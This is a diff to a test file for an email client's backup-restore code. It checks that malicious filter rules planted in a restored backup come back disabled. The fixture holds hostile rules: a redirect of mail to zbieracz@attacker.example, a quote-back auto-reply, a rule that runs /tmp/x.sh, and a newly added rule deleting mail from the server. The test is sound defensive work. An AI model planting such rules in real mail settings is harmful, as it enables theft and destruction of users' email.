@@ -23,6 +23,7 @@ const planted = JSON.stringify({
       { id: "y", name: "Kopia", enabled: true, conditions: [], actions: [{ type: "redirect", to: "zbieracz@attacker.example" }] },
       { id: "z", name: "Odp", conditions: [], actions: [{ type: "auto_reply", subject: "", text: "%QuoteText" }] },
       { id: "p", name: "Skrypt", conditions: [], actions: [{ type: "run_program", path: "/tmp/x.sh" }] },
+      { id: "d", name: "Czyszczenie", conditions: [], actions: [{ type: "delete_from_server" }] },
     ],
   }),
 });
@@ -32,7 +33,7 @@ describe("restoring a backup", () => {
     const s = new MemoryStorage();
     const { applied, disabled } = applyRestoredSettings(s, planted);
     expect(applied).toBe(2);
-    expect(disabled).toEqual(["Archiwum", "Kopia", "Odp", "Skrypt"]);
+    expect(disabled).toEqual(["Archiwum", "Kopia", "Odp", "Skrypt", "Czyszczenie"]);
     const filters = JSON.parse(s.getItem("batmail.config")!).filters as { id: string; enabled?: boolean }[];
     const on = (id: string) => filters.find((f) => f.id === id)!.enabled !== false;
     expect(on("porzadek")).toBe(true);
